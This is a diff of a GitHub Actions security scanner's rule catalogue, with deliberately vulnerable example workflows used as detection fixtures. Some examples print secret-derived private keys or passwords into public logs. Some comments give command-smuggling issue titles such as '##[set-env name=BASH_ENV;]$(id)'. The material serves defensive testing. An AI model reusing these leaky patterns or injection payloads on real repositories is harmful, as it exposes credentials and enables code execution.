-- fork-pull-request: a job that runs only for a pull request from a fork (pull_request, pull_request_review or pull_request_review_comment, with an if such as github.event.pull_request.head.repo.fork == true or github.event.pull_request.head.repo.full_name != github.repository), in a base repository that is not a fork: the workflow run for a pull request from a fork has no secret except GITHUB_TOKEN, unless the settings of a private repository send secrets to such workflow runs (the fact repo.fork-pr-secrets), so a request that the job sends to a host (with curl, wget or gh api) carries an empty value in the place of a secret other than GITHUB_TOKEN; the rule does not distinguish a workflow run for a pull request from a fork from a workflow run for a pull request from a branch of the repository
+- fork-pull-request: a job that runs only for a pull request from a fork (pull_request, pull_request_review or pull_request_review_comment, with an if such as github.event.pull_request.head.repo.fork == true or github.event.pull_request.head.repo.full_name != github.repository), in a base repository that is not a fork: the workflow run for a pull request from a fork has no secret except GITHUB_TOKEN, unless the settings of a private repository send secrets to such workflow runs (the fact repo.fork-pr-secrets), so a request that the job sends to a host (with curl, wget or gh api) carries an empty value in the place of a secret other than GITHUB_TOKEN; the rule assumes that the settings send the secrets until a file of facts says otherwise
   - finding kinds: secret-exfiltration.untrusted-destination
-  - disposition: todo (needs: same-file, fact)
+  - fact kinds:
+    - repo.fork-pr-secrets (provider: repo-setting, answer that removes the finding: false)
   - example: fork-pull-request.yml (workflow, false-positive)
     ```yaml
     # situation: on pull_request, a job that runs only when the head repository
@@ -53608,9 +54313,9 @@
     #   to the workflow runs for pull requests from forks (the fact
     #   repo.fork-pr-secrets); DEPLOY_TOKEN is empty, so the HTTP request that
     #   the job sends carries no secret to the host.
-    # cause: the rule reads every workflow run of the event pull_request, and
-    #   does not distinguish a workflow run for a pull request from a fork from
-    #   a workflow run for a pull request from a branch of the repository.
+    # cause: the rule does not know the settings of the repository, and
+    #   assumes that they send secrets to the workflow runs for pull requests
+    #   from forks until a file of facts says otherwise (repo.fork-pr-secrets).
     # attack: an attacker who operates the host that DEPLOY_HOST names reads
     #   the Authorization header of the HTTP request.
     # attack-run-behavior: a pull request from a branch of the repository does
@@ -54752,6 +55457,31 @@
                 TOKEN: ${{ secrets.TOKEN }}
               run: PREFIX=${TOKEN:0:12}
       ```
+    - public.declared-name.yml (workflow, true-positive)
+      ```yaml
+      # situation: on push, in a public repository (repo.public true), a step sets
+      #   n to the name PRIVATE_KEY, assigns the private key out of the secret
+      #   GCP_SA_KEY to the variable that n names with declare, and prints
+      #   PRIVATE_KEY.
+      # reason: n holds one literal name when declare runs, and bash assigns the
+      #   private key to PRIVATE_KEY, and the runner does not mask the private
+      #   key.
+      # attack: anyone signed in to GitHub opens the run's log and reads the
+      #   private key.
+      # attack-run-behavior: the step prints "key:" and the private key.
+      on: push
+      permissions: {}
+      jobs:
+        deploy:
+          runs-on: ubuntu-latest
+          steps:
+            - env:
+                GCP_SA_KEY: ${{ secrets.GCP_SA_KEY }}
+              run: |
+                n=PRIVATE_KEY
+                declare "$n=$(echo "$GCP_SA_KEY" | jq -r '.private_key')"
+                echo "key: $PRIVATE_KEY"
+      ```
     - public.default-assignment.yml (workflow, true-positive)
       ```yaml
       # situation: on push, in a public repository (repo.public true), a step sets a
@@ -55532,18 +56262,19 @@
               true | PRIVATE_KEY=$(echo "$GCP_SA_KEY" | jq -r '.private_key')
               echo "key: $PRIVATE_KEY"
     ```
-- name-not-literal: an assignment whose variable name the script does not write as a literal word (n=key; declare "\$n=\$X"; or read -r "\$n"): bash assigns the word after = (with declare) or the line that read reads (with read) to the variable whose name is the value of n, and the rule does not read the assignment
+- name-not-literal: an assignment whose variable name the script does not write as a literal word, and whose name n does not hold one literal name on every path to it (n=\$(printf key); declare "\$n=\$X"; or read -r "\$n"): bash assigns the word after = (with declare) or the line that read reads (with read) to the variable whose name is the value of n, and the rule does not read the assignment
   - finding kinds: secret-in-log.private, secret-in-log.public
   - disposition: todo (needs: same-file)
   - example: name-not-literal.yml (workflow, undetected)
     ```yaml
-    # situation: on push, in a public repository (repo.public true), a step sets n
-    #   to the name PRIVATE_KEY, assigns the private key out of the secret
+    # situation: on push, in a public repository (repo.public true), a step sets
+    #   n to the name PRIVATE_KEY, assigns the private key out of the secret
     #   GCP_SA_KEY to the variable that n names with declare, and prints
     #   PRIVATE_KEY.
     # reason: a todo (the same file): bash assigns the private key to
     #   PRIVATE_KEY, and the runner does not mask the private key.
-    # cause: the variable name of the assignment is not a literal word, so the
+    # cause: the variable name of the assignment is not a literal word, and n
+    #   holds the output of a command substitution, not one literal name, so the
     #   rule does not read the assignment.
     # attack: anyone signed in to GitHub opens the run's log and reads the
     #   private key.
@@ -55557,7 +56288,7 @@
           - env:
               GCP_SA_KEY: ${{ secrets.GCP_SA_KEY }}
             run: |
-              n=PRIVATE_KEY
+              n=$(printf PRIVATE_KEY)
               declare "$n=$(echo "$GCP_SA_KEY" | jq -r '.private_key')"
               echo "key: $PRIVATE_KEY"
     ```
@@ -58383,7 +59114,7 @@
   - consequence: one who may read the repository and fork it, which every member of the enterprise reads for an internal one, can open a pull request that runs their code on the runner, whose state persists for the jobs after it: their secrets, their tokens and the runner's network
   - remedy: turn off Run workflows from fork pull requests, which the rule reads as the fact repo.fork-pr-run-workflows (with the fact false, the rule reports nothing), or run the jobs on GitHub-hosted runners: with a label of a GitHub-hosted runner in runs-on, the rule reports nothing. On self-hosted runners that no pull request from a fork reaches, declare a label of runs-on that only those runners have trusted with the fact repo.runner-label-trusted (true for the label, in a file of facts, --fact, or fact in --config): the rule then reports nothing for the job. An ephemeral runner removes the files and the processes that a job leaves on the machine of the runner before the next job, and the code of a pull request still reaches the network of the runner while the job runs.
   - severity: high (found from the CVSS metrics below by the table)
-  - fact kinds: repo.public (provider: repo-setting), repo.allow-forking (provider: repo-setting), repo.fork-pr-run-workflows (provider: repo-setting)
+  - fact kinds: repo.public (provider: repo-setting), repo.allow-forking (provider: repo-setting), repo.fork-pr-run-workflows (provider: repo-setting), repo.runner-label-trusted (provider: user-supplied)
   - attackers: fork-pr-author
   - preconditions: reader-fork, pr-workflow, runner-persists
   - true positives:
@@ -58475,7 +59206,7 @@
   - consequence: anyone who opens a pull request can run their code on the runner, whose state persists for the jobs after it: their secrets, their tokens and the runner's network
   - remedy: run the jobs of a public repository on GitHub-hosted runners: with a label of a GitHub-hosted runner in runs-on, the rule reports nothing. An owner of the organization can instead put the self-hosted runners in a runner group that does not allow public repositories: no job of the repository reaches those runners; declare a label of runs-on that only those runners have trusted with the fact repo.runner-label-trusted (true for the label, in a file of facts, --fact, or fact in --config), and the rule reports nothing for the job (otherwise the false positive form group-access). An ephemeral runner removes the files and the processes that a job leaves on the machine of the runner before the next job, and the code of a pull request still reaches the network of the runner while the job runs.
   - severity: high (found from the CVSS metrics below by the table)
-  - fact kinds: repo.public (provider: repo-setting)
+  - fact kinds: repo.public (provider: repo-setting), repo.runner-label-trusted (provider: user-supplied)
   - attackers: fork-pr-author
   - preconditions: public-repo, pr-workflow, runner-persists
   - incidents: pytorch-2023
@@ -58670,7 +59401,7 @@
         steps:
           - run: echo
     ```
-- runs-on-expr: a label of runs-on with a \${{ }} that refers to no input of workflow_dispatch and that the rule does not read as values written in the matrix, such as an input of workflow_call, fromJSON, or a value of the matrix in a string with other text (the rule reads the values of the matrix only for a label that is a \${{ matrix.&lt;name> }} alone)
+- runs-on-expr: a label of runs-on with a \${{ }} that refers to no input of workflow_dispatch and that the rule does not read as values written in the matrix, such as an input of workflow_call, fromJSON, or a value of the matrix in a string with other text
   - disposition: todo (needs: same-file)
   - example: runs-on-expr.yml (workflow, inconclusive)
     ```yaml
@@ -59323,6 +60054,34 @@
             - run: ./release.sh "${{ steps.p.outputs.tag }}"
       ```
   - true negatives:
+    - controlled.declared-name.yml (workflow, true-negative)
+      ```yaml
+      # situation: on issues, the step p passes the title of the issue in the
+      #   environment variable TITLE, sets n to the name TITLE, assigns a fixed
+      #   word to the variable that n names with declare, and prints TITLE; the
+      #   release step writes the output tag of the step p into its script.
+      # reason: n holds one literal name when declare runs, and bash assigns the
+      #   fixed word to TITLE, so TITLE holds the fixed word when echo runs, and
+      #   the step does not print the title.
+      # attack: the attacker opens an issue titled x ##[set-output
+      #   name=tag;]$(id).
+      # attack-run-behavior: the step prints "issue: safe", the output tag stays
+      #   empty, and the release step runs with an empty tag.
+      on: issues
+      permissions: {}
+      jobs:
+        j:
+          runs-on: ubuntu-latest
+          steps:
+            - id: p
+              env:
+                TITLE: ${{ github.event.issue.title }}
+              run: |
+                n=TITLE
+                declare "$n=safe"
+                echo "issue: $TITLE"
+            - run: ./release.sh "${{ steps.p.outputs.tag }}"
+      ```
     - controlled.pusher.yml (workflow, true-negative)
       ```yaml
       # situation: on push, the step p prints the name and the email of the
@@ -60624,18 +61383,20 @@
               echo "issue: $TITLE"
           - run: ./release.sh "${{ steps.p.outputs.tag }}"
     ```
-- name-not-literal: a variable of the env of the step that the script sets again by an assignment whose variable name the script does not write as a literal word (n=TITLE; declare "\$n=echo safe"): bash assigns the word after = to the variable whose name is the value of n, so after the assignment the variable of the env holds the word that the script assigns, and the rule still reads the variable as holding the value of the env of the step
+- name-not-literal: a variable of the env of the step that the script sets again by an assignment whose variable name the script does not write as a literal word, and whose name n does not hold one literal name on every path to it (n=\$(printf TITLE); declare "\$n=echo safe"): bash assigns the word after = to the variable whose name is the value of n, so after the assignment the variable of the env holds the word that the script assigns, and the rule still reads the variable as holding the value of the env of the step
   - finding kinds: set-output-injection.controlled
   - disposition: todo (needs: same-file)
   - example: name-not-literal.yml (workflow, false-positive)
     ```yaml
     # situation: on issues, the step p passes the title of the issue in the
-    #   environment variable TITLE, sets n to the name TITLE, assigns a fixed
-    #   word to the variable that n names with declare, and prints TITLE; the
-    #   release step writes the output tag of the step p into its script.
+    #   environment variable TITLE, sets n to the name TITLE by a command
+    #   substitution, assigns a fixed word to the variable that n names with
+    #   declare, and prints TITLE; the release step writes the output tag of the
+    #   step p into its script.
     # reason: bash assigns the fixed word to TITLE, so TITLE holds the fixed
     #   word when echo runs, and the step does not print the title.
-    # cause: the variable name of the assignment is not a literal word, so the
+    # cause: the variable name of the assignment is not a literal word, and n
+    #   holds the output of a command substitution, not one literal name, so the
     #   rule reads TITLE as holding the value of the env.
     # attack: the attacker opens an issue titled x ##[set-output
     #   name=tag;]$(id).
@@ -60651,7 +61412,7 @@
             env:
               TITLE: ${{ github.event.issue.title }}
             run: |
-              n=TITLE
+              n=$(printf TITLE)
               declare "$n=safe"
               echo "issue: $TITLE"
           - run: ./release.sh "${{ steps.p.outputs.tag }}"
@@ -61367,6 +62128,38 @@
   - attackers: log-reader
   - preconditions: part-unmasked, header-printed, command-printed, output-kept, readable-log
   - true positives:
+    - public.and-false-output.yml (workflow, true-positive)
+      ```yaml
+      # situation: on push and on pull_request, in a public repository (repo.public
+      #   true), the env of the job `read` has the whole secret TOKEN, and an
+      #   output of the job `read` is the JSON of github.event_name == 'push' &&
+      #   env and the password of the JSON secret DB; the later job `print`
+      #   prints the output.
+      # reason: on pull_request, the operand before && is false, the output is
+      #   false and the password, which the runner does not mask, so the runner
+      #   keeps the output and the job `print` prints the password.
+      # attack: anyone signed in to GitHub opens the log of the job `print` in a
+      #   run on pull_request and reads the password.
+      # attack-run-behavior: on pull_request, the header of the step of the job
+      #   `print` shows the run: script of the step with the password in it,
+      #   unmasked.
+      on: [push, pull_request]
+      permissions: {}
+      jobs:
+        read:
+          runs-on: ubuntu-latest
+          env:
+            TOKEN: ${{ secrets.TOKEN }}
+          outputs:
+            credential: ${{ toJSON(github.event_name == 'push' && env) }}-${{ fromJSON(secrets.DB).password }}
+          steps:
+            - run: echo read
+        print:
+          needs: read
+          runs-on: ubuntu-latest
+          steps:
+            - run: echo "${{ needs.read.outputs.credential }}"
+      ```
     - public.case-output.yml (workflow, true-positive)
       ```yaml
       # situation: on push, in a public repository (repo.public true), an output of
@@ -61450,6 +62243,38 @@
             - env:
                 PASSWORD: ${{ fromJSON(env.DB).password }}
               run: ./migrate.sh
+      ```
+    - public.env-missing-output.yml (workflow, true-positive)
+      ```yaml
+      # situation: on push and on pull_request, in a public repository (repo.public
+      #   true), the env of the job `read` has the whole secret TOKEN under push,
+      #   and an output of the job `read` is env[github.event_name] and the
+      #   password of the JSON secret DB; the later job `print` prints the output.
+      # reason: on pull_request, the env has no variable pull_request,
+      #   env[github.event_name] is null, and the output has only the password,
+      #   which the runner does not mask, so the runner keeps the output and the
+      #   job `print` prints the password.
+      # attack: anyone signed in to GitHub opens the log of the job `print` in a
+      #   run on pull_request and reads the password.
+      # attack-run-behavior: on pull_request, the header of the step of the job
+      #   `print` shows the run: script of the step with the password in it,
+      #   unmasked.
+      on: [push, pull_request]
+      permissions: {}
+      jobs:
+        read:
+          runs-on: ubuntu-latest
+          env:
+            push: ${{ secrets.TOKEN }}
+          outputs:
+            credential: ${{ env[github.event_name] }}-${{ fromJSON(secrets.DB).password }}
+          steps:
+            - run: echo read
+        print:
+          needs: read
+          runs-on: ubuntu-latest
+          steps:
+            - run: echo "${{ needs.read.outputs.credential }}"
       ```
     - public.job-output.yml (workflow, true-positive)
       ```yaml
@@ -61668,7 +62493,7 @@
           - if: fromJSON(env.CONFIG).user != ''
             run: ./deploy.sh
     ```
-- output-with-secret: an output of a job whose value the rule reads as having a value that the runner masks in every run, while the value has no value that the runner masks in some runs: a whole secret that is empty in some runs (a secret that is not set), an operand before && that is false in some runs (github.event_name == 'push' && env), or env&#91;INDEX] whose INDEX names a variable that the env does not have in some runs. The rule assumes that the runner drops the output, and so the rule does not follow the output to the jobs that read the output; in a run where the value has no value that the runner masks, the value taken out of a secret reaches the later job
+- output-with-secret: an output of a job whose value the rule reads as having a value that the runner masks in every run, while the value has no value that the runner masks in some runs: a whole secret that is empty in some runs (a secret that is not set). The rule assumes that the runner drops the output, and so the rule does not follow the output to the jobs that read the output; in a run where the value has no value that the runner masks, the value taken out of a secret reaches the later job
   - finding kinds: unmasked-secret-exposure.private, unmasked-secret-exposure.public
   - disposition: todo (needs: same-file)
   - example: output-with-secret.yml (workflow, undetected)
@@ -61695,75 +62520,6 @@
         runs-on: ubuntu-latest
         outputs:
           credential: ${{ secrets.OPTIONAL_TOKEN }}${{ fromJSON(secrets.DB).password }}
-        steps:
-          - run: echo read
-      print:
-        needs: read
-        runs-on: ubuntu-latest
-        steps:
-          - run: echo "${{ needs.read.outputs.credential }}"
-    ```
-  - example: output-with-secret.and-false.yml (workflow, undetected)
-    ```yaml
-    # situation: on push and on pull_request, the env of the job `read` has the
-    #   whole secret TOKEN, and an output of the job `read` is the JSON of
-    #   github.event_name == 'push' && env and the password of the JSON secret
-    #   DB; the later job `print` prints the output.
-    # reason: a todo (the same file): on pull_request, the operand before && is
-    #   false, the output is false and the password, which the runner does not
-    #   mask, so the runner keeps the output and the job `print` prints the
-    #   password.
-    # cause: the rule reads the value of && as the last operand, the env with
-    #   the whole secret TOKEN, and assumes that the runner drops the output.
-    # attack: one who may read the log of the run opens the log of the job
-    #   `print` in a run on pull_request.
-    # attack-run-behavior: on pull_request, the header of the step of the job
-    #   `print` shows the run: script of the step with the password in it,
-    #   unmasked.
-    on: [push, pull_request]
-    permissions: {}
-    jobs:
-      read:
-        runs-on: ubuntu-latest
-        env:
-          TOKEN: ${{ secrets.TOKEN }}
-        outputs:
-          credential: ${{ toJSON(github.event_name == 'push' && env) }}-${{ fromJSON(secrets.DB).password }}
-        steps:
-          - run: echo read
-      print:
-        needs: read
-        runs-on: ubuntu-latest
-        steps:
-          - run: echo "${{ needs.read.outputs.credential }}"
-    ```
-  - example: output-with-secret.env-missing.yml (workflow, undetected)
-    ```yaml
-    # situation: on push and on pull_request, the env of the job `read` has the
-    #   whole secret TOKEN under push, and an output of the job `read` is
-    #   env[github.event_name] and the password of the JSON secret DB; the
-    #   later job `print` prints the output.
-    # reason: a todo (the same file): on pull_request, the env has no variable
-    #   pull_request, env[github.event_name] is null, and the output has only
-    #   the password, which the runner does not mask, so the runner keeps the
-    #   output and the job `print` prints the password.
-    # cause: the rule reads env[github.event_name] as one of the variables of
-    #   the env, each with a whole secret, and assumes that the runner drops the
-    #   output.
-    # attack: one who may read the log of the run opens the log of the job
-    #   `print` in a run on pull_request.
-    # attack-run-behavior: on pull_request, the header of the step of the job
-    #   `print` shows the run: script of the step with the password in it,
-    #   unmasked.
-    on: [push, pull_request]
-    permissions: {}
-    jobs:
-      read:
-        runs-on: ubuntu-latest
-        env:
-          push: ${{ secrets.TOKEN }}
-        outputs:
-          credential: ${{ env[github.event_name] }}-${{ fromJSON(secrets.DB).password }}
         steps:
           - run: echo read
       print:
@@ -63916,6 +64672,33 @@
             - run: echo next
       ```
   - true negatives:
+    - controlled.declared-name.yml (workflow, true-negative)
+      ```yaml
+      # situation: on issues, a job sets ACTIONS_ALLOW_UNSECURE_COMMANDS to true
+      #   in its env; a step passes the title of the issue in the environment
+      #   variable T, sets n to the name T, assigns a fixed word to the variable
+      #   that n names with declare, and prints T; a step comes after.
+      # reason: n holds one literal name when declare runs, and bash assigns the
+      #   fixed word to T, so T holds the fixed word when echo runs, and the step
+      #   does not print the title.
+      # attack: the attacker titles the issue ##[set-env name=BASH_ENV;]$(id).
+      # attack-run-behavior: the step prints "issue: safe"; nothing is set.
+      on: issues
+      permissions: {}
+      jobs:
+        j:
+          runs-on: ubuntu-latest
+          env:
+            ACTIONS_ALLOW_UNSECURE_COMMANDS: true
+          steps:
+            - env:
+                T: ${{ github.event.issue.title }}
+              run: |
+                n=T
+                declare "$n=safe"
+                echo "issue: $T"
+            - run: echo next
+      ```
     - controlled.pusher.yml (workflow, true-negative)
       ```yaml
       # situation: on push, a job sets ACTIONS_ALLOW_UNSECURE_COMMANDS to true,
@@ -65501,18 +66284,20 @@
               echo "issue: $T"
           - run: echo next
     ```
-- name-not-literal: a variable of the env of the step that the script sets again by an assignment whose variable name the script does not write as a literal word (n=TITLE; declare "\$n=echo safe"): bash assigns the word after = to the variable whose name is the value of n, so after the assignment the variable of the env holds the word that the script assigns, and the rule still reads the variable as holding the value of the env of the step
+- name-not-literal: a variable of the env of the step that the script sets again by an assignment whose variable name the script does not write as a literal word, and whose name n does not hold one literal name on every path to it (n=\$(printf TITLE); declare "\$n=echo safe"): bash assigns the word after = to the variable whose name is the value of n, so after the assignment the variable of the env holds the word that the script assigns, and the rule still reads the variable as holding the value of the env of the step
   - finding kinds: unsecure-commands.controlled
   - disposition: todo (needs: same-file)
   - example: name-not-literal.yml (workflow, false-positive)
     ```yaml
     # situation: on issues, a job sets ACTIONS_ALLOW_UNSECURE_COMMANDS to true
     #   in its env; a step passes the title of the issue in the environment
-    #   variable T, sets n to the name T, assigns a fixed word to the variable
-    #   that n names with declare, and prints T; a step comes after.
+    #   variable T, sets n to the name T by a command substitution, assigns a
+    #   fixed word to the variable that n names with declare, and prints T; a
+    #   step comes after.
     # reason: bash assigns the fixed word to T, so T holds the fixed word when
     #   echo runs, and the step does not print the title.
-    # cause: the variable name of the assignment is not a literal word, so the
+    # cause: the variable name of the assignment is not a literal word, and n
+    #   holds the output of a command substitution, not one literal name, so the
     #   rule reads T as holding the value of the env.
     # attack: the attacker titles the issue ##[set-env name=BASH_ENV;]$(id).
     # attack-run-behavior: the step prints "issue: safe"; nothing is set.
@@ -65527,7 +66312,7 @@
           - env:
               T: ${{ github.event.issue.title }}
             run: |
-              n=T
+              n=$(printf T)
               declare "$n=safe"
               echo "issue: $T"
           - run: echo next
@@ -70871,7 +71656,7 @@
             run: |
               python ${GITHUB_WORKSPACE}/.github/workflows/changelog.py
     ```
-- artifact: the code of a pull request brought by the artifact of a run it drives: artifact-poisoning reports it
+- artifact: the code of a pull request brought by the artifact of a run it drives: artifact-poisoning reports it when actions/download-artifact fetches it; a command of a run that fetches it (gh run download) stays undetected, as artifact-poisoning declares under run-command
   - finding kinds: untrusted-checkout.executed, untrusted-checkout.checkout
   - disposition: other-rule (rule: artifact-poisoning)
   - example: artifact.yml (workflow, undetected)
@@ -74335,7 +75120,7 @@
               git checkout pr
               npm ci
     ```
-- artifact: the code of a pull request brought by the artifact of a run it drives: artifact-poisoning reports it
+- artifact: the code of a pull request brought by the artifact of a run it drives: artifact-poisoning reports it when actions/download-artifact fetches it; a command of a run that fetches it (gh run download) stays undetected, as artifact-poisoning declares under run-command
   - finding kinds: untrusted-checkout-toctou.mutable-ref
   - disposition: other-rule (rule: artifact-poisoning)
   - example: artifact.yml (workflow, undetected)
